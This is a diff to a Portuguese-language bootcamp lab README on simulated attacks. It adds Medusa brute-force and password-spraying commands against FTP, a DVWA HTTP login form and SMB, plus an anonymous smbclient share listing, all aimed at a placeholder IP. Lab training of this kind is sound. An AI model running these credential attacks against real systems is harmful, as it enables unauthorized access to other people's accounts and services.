@@ -12,3 +12,13 @@ Projeto prático do bootcamp de cibersegurança da DIO (**Simulando um Ataque de
 ```bash
 ping -c 4 <IP_ALVO>
 nmap -sV -p 21,22,80,139,445 <IP_ALVO>
+
+medusa -h <IP_ALVO> -U wordlists/users.txt -P wordlists/passwords.txt -M ftp -T 4
+
+medusa -h <IP_ALVO> -u admin -P wordlists/passwords.txt -M http \
+  -m DIR:/dvwa/login.php \
+  -m FORM:user_token \
+  -m DENY:"Login failed"
+
+  smbclient -L //<IP_ALVO> -N
+medusa -h <IP_ALVO> -U wordlists/users.txt -p <SENHA_COMUM> -M smbnt
